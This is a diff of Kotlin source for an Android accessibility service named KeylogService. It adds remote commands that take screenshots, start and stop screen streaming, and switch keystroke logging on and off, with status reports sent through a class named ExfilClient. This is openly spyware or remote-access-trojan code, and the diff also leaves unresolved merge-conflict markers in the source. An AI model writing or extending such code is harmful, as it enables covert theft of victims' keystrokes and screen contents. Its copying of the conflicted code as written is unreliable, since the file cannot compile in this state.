@@ -2,6 +2,10 @@ package com.ujicoba
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.GestureDescription
+<<<<<<< HEAD
+=======
+import android.content.Intent
+>>>>>>> 0f58d4c (fix 8)
 import android.graphics.Path
 import android.os.Handler
 import android.os.Looper
@@ -12,6 +16,10 @@ class KeylogService : AccessibilityService() {
 
     private val handler = Handler(Looper.getMainLooper())
     private val active = AtomicBoolean(true)
+<<<<<<< HEAD
+=======
+    @Volatile private var keylogEnabled = true
+>>>>>>> 0f58d4c (fix 8)
 
     private val pollRunnable = object : Runnable {
         override fun run() {
@@ -28,6 +36,10 @@ class KeylogService : AccessibilityService() {
     }
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+<<<<<<< HEAD
+=======
+        if (!keylogEnabled) return
+>>>>>>> 0f58d4c (fix 8)
         event ?: return
         val node = event.source
         val pkg = event.packageName?.toString() ?: ""
@@ -60,6 +72,32 @@ class KeylogService : AccessibilityService() {
                       parts[3].toFloat(), parts[4].toFloat(),
                       parts[5].toLong())
             }
+<<<<<<< HEAD
+=======
+            "screenshot" -> {
+                val i = Intent(this, ScreenCaptureService::class.java)
+                i.action = ScreenCaptureService.ACTION_SCREENSHOT_ONCE
+                startService(i)
+            }
+            "stream_start" -> {
+                val i = Intent(this, ScreenCaptureService::class.java)
+                i.action = ScreenCaptureService.ACTION_START_STREAM
+                startService(i)
+            }
+            "stream_stop" -> {
+                val i = Intent(this, ScreenCaptureService::class.java)
+                i.action = ScreenCaptureService.ACTION_STOP_STREAM
+                startService(i)
+            }
+            "keylog_start" -> {
+                keylogEnabled = true
+                ExfilClient.send("CMD|keylog_start|OK")
+            }
+            "keylog_stop" -> {
+                keylogEnabled = false
+                ExfilClient.send("CMD|keylog_stop|OK")
+            }
+>>>>>>> 0f58d4c (fix 8)
         }
     }
 
